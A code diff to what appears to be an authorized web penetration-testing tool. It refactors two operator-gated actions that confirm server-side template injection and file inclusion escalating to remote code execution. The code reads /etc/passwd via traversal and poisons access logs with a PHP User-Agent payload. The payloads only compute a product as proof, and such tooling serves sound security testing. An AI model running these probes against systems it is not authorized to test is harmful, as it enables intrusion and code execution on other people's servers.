@@ -19,6 +19,7 @@ Every action is HIGH risk and therefore ceiling-gated: it runs only when the
 operator has raised `--max-risk` to HIGH for an authorized engagement.
 """
 
+import re
 import secrets
 import time
 
@@ -228,6 +229,41 @@ _SSTI_RCE = (
 )
 
 
+async def probe_ssti_rce(fetch, *, baseline_value: str = "bhs-baseline") -> dict:
+    """Prove template injection reaches code execution over `fetch`.
+
+    `fetch(value, timeout=15)` returns ``(elapsed_seconds, raw_curl_dict)``.
+    Each engine-specific chain runs `echo $((a*b))` through the template and
+    must return the computed product without the operands; reflection is not
+    execution.
+    """
+    _elapsed, baseline = await fetch(baseline_value, timeout=15)
+    if not baseline.get("status"):
+        return {"confirmed": False, "confidence": "TENTATIVE",
+                "error": "baseline request failed"}
+
+    a, b, expected = _challenge()
+    for label, template in _SSTI_RCE:
+        # Not str.format: several engine payloads legitimately contain braces.
+        payload = template.replace("{a}", str(a)).replace("{b}", str(b))
+        _elapsed, raw = await fetch(payload, timeout=15)
+        if not _computed(_body(raw), expected, a, b):
+            continue
+        _elapsed, again = await fetch(payload, timeout=15)
+        if not _computed(_body(again), expected, a, b):
+            continue
+        return {
+            "confirmed": True, "confidence": "CONFIRMED",
+            "data": {"engine": label, "computed": expected,
+                     "status": _status(raw), "payload": payload},
+            "evidence": {"action": "web.ssti.rce", "engine": label,
+                         "proof": f"template ran echo {a}*{b}={expected}"},
+        }
+
+    return {"confirmed": False, "confidence": "TENTATIVE",
+            "error": "no template engine executed the command payload"}
+
+
 @action(
     id="web.ssti.rce",
     risk="HIGH",
@@ -250,39 +286,27 @@ async def ssti_rce(ctx: ActionContext) -> ActionResult:
         return ActionResult(False, error="url and param are required")
     method = str(ctx.params.get("method") or "GET").upper()
     headers = session_headers(ctx)
+    identity = str(ctx.params.get("identity") or "").strip() or None
 
-    baseline = await curl(dedupe_param(url, param, "bhs-baseline"),
-                          method=method, headers=headers, output="full",
-                          follow_redirects=False)
-    if not baseline.get("status"):
-        return ActionResult(False, confidence="TENTATIVE",
-                            error="baseline request failed")
+    async def fetch(value: str, timeout: int = 15):
+        start = time.monotonic()
+        kwargs = {"method": method, "headers": headers, "output": "full",
+                  "follow_redirects": False, "timeout": timeout}
+        if identity:
+            kwargs["identity"] = identity
+        raw = await curl(dedupe_param(url, param, value), **kwargs)
+        return time.monotonic() - start, raw
 
-    a, b, expected = _challenge()
-    for label, template in _SSTI_RCE:
-        # Not str.format: several engine payloads legitimately contain braces.
-        payload = template.replace("{a}", str(a)).replace("{b}", str(b))
-        raw = await curl(dedupe_param(url, param, payload), method=method,
-                         headers=headers, output="full",
-                         follow_redirects=False)
-        if not _computed(_body(raw), expected, a, b):
-            continue
-        again = await curl(dedupe_param(url, param, payload), method=method,
-                           headers=headers, output="full",
-                           follow_redirects=False)
-        if not _computed(_body(again), expected, a, b):
-            continue
-        return ActionResult(
-            True, confidence="CONFIRMED",
-            data={"url": url, "param": param, "engine": label,
-                  "computed": expected, "status": _status(raw)},
-            evidence={"action": "web.ssti.rce", "engine": label,
-                      "proof": f"template ran echo {a}*{b}={expected}"},
-        )
-
+    outcome = await probe_ssti_rce(fetch)
+    if not outcome.get("confirmed"):
+        return ActionResult(False, confidence=outcome.get("confidence",
+                                                         "TENTATIVE"),
+                            error=outcome.get("error"))
     return ActionResult(
-        False, confidence="TENTATIVE",
-        error="no template engine executed the command payload")
+        True, confidence=outcome["confidence"],
+        data={"url": url, "param": param, **outcome["data"]},
+        evidence=outcome["evidence"],
+    )
 
 
 # ── LFI → code execution ─────────────────────────────────────────────────
@@ -304,6 +328,65 @@ _PASSWD = "root:x:0:0:"
 
 def _include(path: str) -> str:
     return _TRAVERSAL + path.lstrip("/")
+
+
+def _passwd_seen(body: str) -> bool:
+    """POSIX passwd evidence; macOS uses `root:*:0:0:` instead of `root:x:`."""
+    return bool(re.search(r"root:[^:\r\n]*:0:0:", str(body or "")))
+
+
+async def probe_lfi_rce(fetch, *, log_paths=None) -> dict:
+    """Escalate confirmed file inclusion to PHP log-poisoning execution.
+
+    `fetch(value, timeout=15, extra_headers=None)` returns
+    ``(elapsed_seconds, raw_curl_dict)``. The parameter must first read
+    `/etc/passwd`; the PHP payload is written into an access log via
+    User-Agent, included through the same parameter, and the computed product
+    must appear without raw `<?php` source.
+    """
+    paths = tuple(log_paths or _LOG_FILES)
+    _elapsed, probe = await fetch(_include("/etc/passwd"), timeout=15)
+    if not _passwd_seen(_body(probe)):
+        return {
+            "confirmed": False, "confidence": "TENTATIVE",
+            "error": "file inclusion not confirmed; refusing to escalate blind",
+        }
+
+    a, b, expected = _challenge()
+    php = f"<?php echo {a}*{b}; ?>"
+    poison_headers = {"User-Agent": php}
+    # Write the payload into the log first, on the same host and path.
+    await fetch("", timeout=15, extra_headers=poison_headers)
+
+    for log_path in paths:
+        _elapsed, raw = await fetch(
+            _include(log_path), timeout=15, extra_headers=poison_headers)
+        text = _body(raw)
+        if str(expected) not in text or "<?php" in text:
+            # Either the include failed or the log line was echoed as text:
+            # raw source is not execution.
+            continue
+        _elapsed, again = await fetch(
+            _include(log_path), timeout=15, extra_headers=poison_headers)
+        if str(expected) not in _body(again):
+            continue
+        return {
+            "confirmed": True, "confidence": "CONFIRMED",
+            "data": {"technique": "log-poisoning", "log": log_path,
+                     "computed": expected, "status": _status(raw),
+                     "payload": php},
+            "evidence": {
+                "action": "web.lfi.rce", "technique": "log poisoning",
+                "log": log_path,
+                "proof": f"included PHP computed {a}*{b}={expected}",
+            },
+        }
+
+    return {
+        "confirmed": False, "confidence": "TENTATIVE",
+        "error": ("file inclusion confirmed, but no log line executed the "
+                  "poisoned payload"),
+    }
 
 
 @action(
@@ -329,51 +412,31 @@ async def lfi_rce(ctx: ActionContext) -> ActionResult:
         return ActionResult(False, error="url and param are required")
     method = str(ctx.params.get("method") or "GET").upper()
     headers = session_headers(ctx)
+    identity = str(ctx.params.get("identity") or "").strip() or None
+    log_paths = ctx.params.get("log_paths")
+    if not isinstance(log_paths, (list, tuple)):
+        log_paths = None
 
-    # Self-check: the parameter has to be file inclusion before escalation is
-    # meaningful. A traversal that reads /etc/passwd is proof; anything less
-    # returns a clean "not LFI" rather than a lucky code-execution claim.
-    probe = await curl(dedupe_param(url, param, _include("/etc/passwd")),
-                       method=method, headers=headers, output="full",
-                       follow_redirects=False)
-    if _PASSWD not in _body(probe):
-        return ActionResult(
-            False, confidence="TENTATIVE",
-            error="file inclusion not confirmed; refusing to escalate blind")
+    async def fetch(value: str, timeout: int = 15, extra_headers=None):
+        request_headers = dict(headers)
+        if extra_headers:
+            request_headers.update(extra_headers)
+        start = time.monotonic()
+        kwargs = {"method": method, "headers": request_headers,
+                  "output": "full", "follow_redirects": False,
+                  "timeout": timeout}
+        if identity:
+            kwargs["identity"] = identity
+        raw = await curl(dedupe_param(url, param, value), **kwargs)
+        return time.monotonic() - start, raw
 
-    a, b, expected = _challenge()
-    php = f"<?php echo {a}*{b}; ?>"
-    poison_headers = dict(headers)
-    poison_headers["User-Agent"] = php
-    # Write the payload into the log first, on the same host and path.
-    await curl(url, method=method, headers=poison_headers, output="full",
-               follow_redirects=False)
-
-    for log_path in _LOG_FILES:
-        raw = await curl(dedupe_param(url, param, _include(log_path)),
-                         method=method, headers=poison_headers, output="full",
-                         follow_redirects=False)
-        text = _body(raw)
-        if str(expected) not in text or "<?php" in text:
-            # Either the include failed or the log line was echoed as text:
-            # raw source is not execution.
-            continue
-        again = await curl(dedupe_param(url, param, _include(log_path)),
-                           method=method, headers=poison_headers,
-                           output="full", follow_redirects=False)
-        if str(expected) not in _body(again):
-            continue
-        return ActionResult(
-            True, confidence="CONFIRMED",
-            data={"url": url, "param": param, "technique": "log-poisoning",
-                  "log": log_path, "computed": expected,
-                  "status": _status(raw)},
-            evidence={"action": "web.lfi.rce", "technique": "log poisoning",
-                      "log": log_path,
-                      "proof": f"included PHP computed {a}*{b}={expected}"},
-        )
-
+    outcome = await probe_lfi_rce(fetch, log_paths=log_paths)
+    if not outcome.get("confirmed"):
+        return ActionResult(False, confidence=outcome.get("confidence",
+                                                         "TENTATIVE"),
+                            error=outcome.get("error"))
     return ActionResult(
-        False, confidence="TENTATIVE",
-        error=("file inclusion confirmed, but no log line executed the "
-               "poisoned payload"))
+        True, confidence=outcome["confidence"],
+        data={"url": url, "param": param, **outcome["data"]},
+        evidence=outcome["evidence"],
+    )
